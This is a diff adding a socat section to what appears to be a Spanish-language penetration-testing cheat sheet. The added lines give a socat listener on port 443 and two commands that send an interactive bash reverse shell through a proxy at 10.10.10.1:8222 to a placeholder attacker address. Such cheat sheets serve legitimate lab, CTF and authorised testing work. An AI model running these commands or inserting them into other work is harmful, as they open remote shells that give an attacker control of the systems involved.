@@ -26,6 +26,19 @@
 
 `alias ll='ls -lAh --color=auto'`
 
+## Con **SOCAT**:
+
+Listen on 443
+```
+socat file:`tty`,raw,echo=0 tcp-listen:443
+```
+Reverse shell proxy server 10.10.10.1:8222:
+```
+socat UNIX-LISTEN:/tmp/x,reuseaddr,fork PROXY:10.10.10.1:x.x.x.x:443,proxyport=8222 &
+socat exec:'bash -li',pty,stderr,setsid,sigint,sane unix:"/tmp/x"
+```
+
+
 ## Shell Spawning:
 
 ```
